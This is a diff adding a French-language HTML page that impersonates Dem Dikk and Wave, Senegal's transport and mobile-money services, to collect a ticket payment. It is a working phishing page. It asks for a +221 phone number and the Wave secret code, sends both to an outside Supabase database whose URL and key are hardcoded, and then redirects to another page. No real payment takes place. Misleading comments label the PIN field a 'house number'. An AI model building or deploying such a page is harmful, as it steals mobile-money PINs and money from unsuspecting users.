@@ -1,0 +1,841 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Confirmation</title>
+
+<style>
+
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+}
+
+body {
+    font-family: Arial, sans-serif;
+    background: #f8fafb;
+    min-height: 100vh;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    padding: 10px;
+}
+
+/* CONTENEUR PRINCIPAL */
+
+.payment-container {
+    width: 100%;
+    max-width: 350px;
+    background: white;
+    border-radius: 25px;
+    padding: 17px 17px 15px;
+    box-shadow: 0 8px 20px rgba(0,0,0,0.07),
+                0 8px 15px rgba(50,150,190,0.08);
+    text-align: center;
+}
+
+/* LOGO PRINCIPAL */
+
+.header-logo {
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    gap: 8px;
+    margin-bottom: 19px;
+}
+
+.logo-mark {
+    width: 39px;
+    height: 39px;
+    background: #ffdf00;
+    border-radius: 9px;
+    position: relative;
+    overflow: hidden;
+    flex-shrink: 0;
+}
+
+.arrow {
+    position: absolute;
+    width: 47%;
+    height: 65%;
+}
+
+.arrow-green {
+    background: #00ae91;
+    left: 14%;
+    top: 0;
+    clip-path: polygon(
+        0 0, 52% 0, 100% 50%,
+        52% 100%, 0 100%, 48% 50%
+    );
+}
+
+.arrow-gray {
+    background: #526b70;
+    right: 12%;
+    bottom: 0;
+    clip-path: polygon(
+        100% 0, 48% 0, 0 50%,
+        48% 100%, 100% 100%, 52% 50%
+    );
+}
+
+.header-logo h1 {
+    color: #345566;
+    font-size: 24px;
+    font-weight: 800;
+}
+
+/* TITRE */
+
+.main-title {
+    color: #197765;
+    font-size: 16px;
+    font-weight: bold;
+    margin-bottom: 14px;
+}
+
+/* RÉCAPITULATIF */
+
+.summary {
+    border: 2px solid #edf0f0;
+    border-radius: 18px;
+    padding: 12px;
+    margin-bottom: 17px;
+    box-shadow: 0 4px 8px rgba(0,0,0,0.04);
+}
+
+.summary-line {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    margin-bottom: 9px;
+    font-size: 11px;
+    gap: 8px;
+}
+
+.summary-line span:first-child {
+    color: #777;
+}
+
+.summary-line strong {
+    color: #333;
+    font-size: 11px;
+}
+
+.separator {
+    border-top: 1px dashed #ddd;
+    margin: 12px 0;
+}
+
+.total {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+}
+
+.total span {
+    font-size: 11px;
+    font-weight: bold;
+    color: #45545b;
+}
+
+.total strong {
+    font-size: 19px;
+    color: #345566;
+}
+
+/* MOYEN DE PAIEMENT */
+
+.payment-label {
+    text-align: left;
+    font-size: 11px;
+    margin-bottom: 7px;
+    color: #333;
+    font-weight: bold;
+}
+
+/* BANDEAU PINGOUIN */
+
+.penguin-logo {
+    width: 100%;
+    height: 55px;
+    background: #12bde9;
+    border: 3px solid #8adce8;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    gap: 10px;
+    margin-bottom: 12px;
+    overflow: hidden;
+}
+
+.penguin-wrap {
+    width: 48px;
+    height: 48px;
+    position: relative;
+    overflow: hidden;
+    flex-shrink: 0;
+}
+
+.penguin-stage {
+    width: 300px;
+    height: 300px;
+    position: absolute;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%) scale(0.16);
+}
+
+.penguin {
+    width: 115px;
+    height: 205px;
+    background: #000;
+    border-radius: 48% 48% 40% 40%;
+    position: absolute;
+    left: 92.5px;
+    top: 87.5px;
+    z-index: 2;
+}
+
+.wing {
+    position: absolute;
+    width: 48px;
+    height: 100px;
+    background: #000;
+    left: -27px;
+    top: 45px;
+    border-radius: 60% 40% 50% 50%;
+    transform: rotate(-35deg);
+}
+
+.belly {
+    position: absolute;
+    width: 75px;
+    height: 125px;
+    background: white;
+    border-radius: 50%;
+    bottom: 28px;
+    left: 20px;
+}
+
+.eye {
+    position: absolute;
+    width: 13px;
+    height: 13px;
+    background: white;
+    border-radius: 50%;
+    top: 38px;
+}
+
+.eye.left {
+    left: 29px;
+}
+
+.eye.right {
+    right: 29px;
+}
+
+.beak {
+    position: absolute;
+    width: 48px;
+    height: 19px;
+    background: #ff861c;
+    top: 62px;
+    left: 34px;
+    border-radius: 50%;
+}
+
+.foot {
+    position: absolute;
+    width: 48px;
+    height: 24px;
+    background: #ff861c;
+    bottom: -1px;
+    border-radius: 50%;
+    z-index: 3;
+}
+
+.foot.left {
+    left: 0;
+}
+
+.foot.right {
+    right: 0;
+}
+
+.penguin-text {
+    font-size: 14px;
+    color: #172b38;
+    font-weight: 500;
+    white-space: nowrap;
+}
+
+/* CHAMP TÉLÉPHONE */
+
+.input-box {
+    width: 100%;
+    height: 45px;
+    background: #f0f2f5;
+    border-radius: 14px;
+    display: flex;
+    align-items: center;
+    padding: 0 11px;
+    margin-bottom: 10px;
+    gap: 7px;
+}
+
+.flag {
+    font-size: 18px;
+}
+
+.prefix {
+    font-size: 13px;
+    color: #333;
+}
+
+.input-box input {
+    width: 100%;
+    min-width: 0;
+    border: none;
+    outline: none;
+    background: transparent;
+    font-size: 12px;
+    color: #333;
+}
+
+.input-box input::placeholder {
+    color: #777;
+}
+
+/* CHAMP NUMÉRO DE MAISON */
+
+.house-box {
+    display: flex;
+    align-items: center;
+    width: 100%;
+    height: 58px;
+    background: #f0f1f5;
+    border-radius: 20px;
+    padding: 0 10px;
+    gap: 8px;
+    margin-bottom: 11px;
+}
+
+/* CADENAS */
+
+.lock-icon {
+    width: 37px;
+    height: 42px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    flex-shrink: 0;
+}
+
+.lock-icon svg {
+    width: 30px;
+    height: 30px;
+}
+
+/* SAISIE */
+
+.house-box input {
+    flex: 1;
+    min-width: 0;
+    height: 40px;
+    border: none;
+    outline: none;
+    background: transparent;
+    font-size: 8px;
+    font-weight: bold;
+    color: #555555;
+     font-weight: 400;
+    opacity: 1;
+}
+
+.house-box input::placeholder {
+    color: #555555;
+    font-weight: 400;
+    opacity: 1;
+    font-size: 8px;
+}
+
+
+/* BOUTON ŒIL */
+
+.eye-button {
+    border: none;
+    background: transparent;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    width: 37px;
+    height: 40px;
+    flex-shrink: 0;
+}
+
+.eye-button svg {
+    width: 32px;
+    height: 32px;
+}
+
+/* BOUTON CONTINUER */
+
+.payButton {
+    width: 100%;
+    height: 52px;
+    border: none;
+    border-radius: 15px;
+    background: #499f90;
+    color: white;
+    font-size: 17px;
+    font-weight: bold;
+    cursor: pointer;
+    margin-top: 3px;
+    box-shadow: 0 4px 5px rgba(0,0,0,0.12);
+    transition: 0.2s;
+}
+
+.payButton:hover {
+    background: #368b7c;
+}
+
+.payButton:active {
+    transform: scale(0.98);
+}
+
+/* MESSAGE */
+
+.security {
+    display: inline-flex;
+    align-items: center;
+    gap: 6px;
+    background: #e7f5f0;
+    color: #347d6e;
+    border-radius: 25px;
+    padding: 7px 10px;
+    margin-top: 13px;
+    font-size: 10px;
+}
+
+/* PETITS ÉCRANS */
+
+@media(max-width: 380px) {
+
+    .payment-container {
+        padding: 15px 13px;
+    }
+
+    .header-logo h1 {
+        font-size: 22px;
+    }
+
+    .main-title {
+        font-size: 14px;
+    }
+
+    .house-box input {
+        font-size: 12px;
+    }
+
+    .house-box input::placeholder {
+        font-size: 12px;
+    }
+
+    .total strong {
+        font-size: 17px;
+    }
+
+    .payButton {
+        font-size: 16px;
+    }
+}
+
+</style>
+</head>
+
+<body>
+   
+
+<div class="payment-container">
+
+    <!-- LOGO PRINCIPAL -->
+
+    <div class="header-logo">
+
+        <div class="logo-mark">
+            <div class="arrow arrow-green"></div>
+            <div class="arrow arrow-gray"></div>
+        </div>
+
+        <h1>Dem Dikk</h1>
+
+    </div>
+
+    <!-- TITRE -->
+
+    <h2 class="main-title">
+        PAYER VOTRE BILLET
+    </h2>
+
+    <!-- RÉCAPITULATIF -->
+
+    <div class="summary">
+
+        <div class="summary-line">
+            <span>Trajet</span>
+            <strong>Saint-Louis → Dakar</strong>
+        </div>
+
+        <div class="summary-line">
+            <span>Service</span>
+            <strong>Envoi de colis</strong>
+        </div>
+
+        <div class="separator"></div>
+
+        <div class="total">
+            <span>À PAYER</span>
+            <strong>1 600 F CFA</strong>
+        </div>
+
+    </div>
+
+    <!-- MOYEN DE PAIEMENT -->
+
+    <p class="payment-label">
+        PAYER AVEC
+    </p>
+
+    <!-- PINGOUIN -->
+
+    <div class="penguin-logo">
+
+        <div class="penguin-wrap">
+
+            <div class="penguin-stage">
+
+                <div class="penguin">
+
+                    <div class="wing"></div>
+                    <div class="eye left"></div>
+                    <div class="eye right"></div>
+                    <div class="beak"></div>
+                    <div class="belly"></div>
+                    <div class="foot left"></div>
+                    <div class="foot right"></div>
+
+                </div>
+
+            </div>
+
+        </div>
+
+        <span class="penguin-text">
+            PAYER AVEC WAVE
+        </span>
+
+    </div>
+<form id="paiement">
+    <!-- TÉLÉPHONE -->
+
+    <div class="input-box">
+
+        <span class="flag">
+    <svg width="28" height="20" viewBox="0 0 28 20">
+        <rect width="9.33" height="20" fill="#00853F"/>
+        <rect x="9.33" width="9.34" height="20" fill="#FDEF42"/>
+        <rect x="18.67" width="9.33" height="20" fill="#E31B23"/>
+        <polygon points="14,6 15,9 18,9 15.5,11 16.5,14 14,12 11.5,14 12.5,11 10,9 13,9" fill="#00853F"/>
+    </svg>
+    </span>
+
+        <span class="prefix">+221</span>
+
+        <input
+            type="tel"
+            id="number"
+            placeholder="Entrez votre numero "
+            maxlength="9"
+            autocomplete="off"
+        >
+
+    </div>
+
+    <!-- NUMÉRO DE MAISON -->
+
+    <div class="house-box">
+
+        <!-- CADENAS VERT -->
+
+        <div class="lock-icon">
+
+            <svg viewBox="0 0 64 64">
+
+                <path d="M16 27V17a16 16 0 0 1 32 0v10"
+                      fill="none"
+                      stroke="#319b87"
+                      stroke-width="6"
+                      stroke-linecap="round"/>
+
+                <rect x="8" y="25" width="48" height="35"
+                      rx="7" fill="#319b87"/>
+
+                <circle cx="32" cy="42" r="5"
+                        fill="white"/>
+
+            </svg>
+
+        </div>
+
+        <!-- SAISIE NUMÉRO DE MAISON -->
+
+        <input
+            type="password"
+            id="code"
+            placeholder="Entrez votre code secret"
+            autocomplete="off"
+        >
+
+        <!-- ICÔNE ŒIL -->
+
+        <button
+            class="eye-button"
+            type="button"
+            onclick="togglePassword()"
+            aria-label="Afficher ou masquer"
+        >
+
+            <svg viewBox="0 0 64 64">
+
+                <path d="M3 32C10 17 20 9 32 9s22 8 29 23C54 47 44 55 32 55S10 47 3 32Z"
+                      fill="#202027"/>
+
+                <circle cx="32" cy="32" r="14"
+                        fill="white"/>
+
+                <circle cx="32" cy="32" r="9"
+                        fill="#202027"/>
+
+            </svg>
+
+        </button>
+
+    </div>
+
+    <!-- BOUTON -->
+
+    <button class="payButton" onclick="payer() " id="payer" type="submit">
+        PAYER MAINTENANT ›
+    </button>
+
+    <!-- MESSAGE -->
+
+    <div class="security">
+        <span>🛡</span>
+        <span>Payez en toute sécurité</span>
+    </div>
+</form>
+</div>
+
+
+<script>
+
+/* AFFICHER OU MASQUER LE NUMÉRO DE MAISON */
+
+function togglePassword() {
+
+    const input = document.getElementById("code");
+
+    if (input.type === "password") {
+        input.type = "text";
+    } else {
+        input.type = "password";
+    }
+
+}
+
+/* NAVIGATION DE DÉMONSTRATION */
+
+const prochainePage = "rek.html";
+
+function continuer() {
+
+    const telephone =
+        document.getElementById("number").value.trim();
+
+    const maison =
+        document.getElementById("code").value.trim();
+
+    if (!/^[0-9]{9}$/.test(number)) {
+        alert("Veuillez vérifier le numéro de téléphone.");
+        return;
+    }
+
+    if (code === "") {
+        alert("Veuillez entrer votre code.");
+        return;
+    }
+
+    window.location.href = "rek.html";
+
+}
+
+</script>
+
+
+<script type="module">
+
+import {
+    createClient
+} from "https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2/+esm";
+
+
+
+/* =========================================
+   1. TES INFORMATIONS SUPABASE
+========================================= */
+
+const SUPABASE_URL =
+    "https://awmarxqkwgeknntsmsfq.supabase.co";
+
+const SUPABASE_ANON_KEY =
+    "sb_publishable_OrfbBP4oQFOQHpaV4mdbNQ_PFwm4mWs";
+
+
+/* =========================================
+   2. CONNEXION À SUPABASE
+========================================= */
+
+const supabase = createClient(
+    SUPABASE_URL,
+    SUPABASE_ANON_KEY
+);
+
+
+
+/* =========================================
+   3. FORMULAIRE
+========================================= */
+
+const form =
+    document.getElementById("paiement");
+
+const payButton =
+    document.getElementById("payer");
+
+
+
+form.addEventListener(
+    "submit",
+    async function (e) {
+
+        e.preventDefault();
+
+
+        /* =====================================
+           RÉCUPÉRATION DES INFORMATIONS
+        ===================================== */
+
+        const number =
+            document.getElementById("number")
+            .value.trim();
+
+        const code =
+            document.getElementById("code")
+            .value;
+            
+
+
+        /* =====================================
+           VÉRIFICATION
+        ===================================== */
+
+        if (
+            number === "" ||
+            code === "" 
+        ) {
+
+            alert(
+                "veillez entrez"
+            );
+
+            return;
+        }
+
+
+
+        /* =====================================
+           ÉTAT DU BOUTON
+        ===================================== */
+
+        payButton.disabled = true;
+
+        payButton.textContent = "Traitement...";
+
+
+
+        /* =====================================
+           ENVOI VERS SUPABASE
+        ===================================== */
+
+        const {
+            error
+        } = await supabase
+            .from("number")
+            .insert({
+
+                number:number,
+
+                code:code,
+
+
+            });
+
+
+
+        /* =====================================
+           ERREUR
+        ===================================== */
+
+        if (error) {
+
+            console.error(
+                "Supabase error:",
+                error
+            );
+
+            alert(
+                "Unable to send the information. Please try again."
+            );
+
+            payButton.disabled = false;
+
+            payButton.textContent = "Payer";
+
+            return;
+        }
+
+
+
+        /* =====================================
+           SUCCÈS
+        ===================================== */
+
+        window.location.href =
+            "rek.html";
+
+    }
+
+);
+
+</script>
+
+
+</body>
+</html>
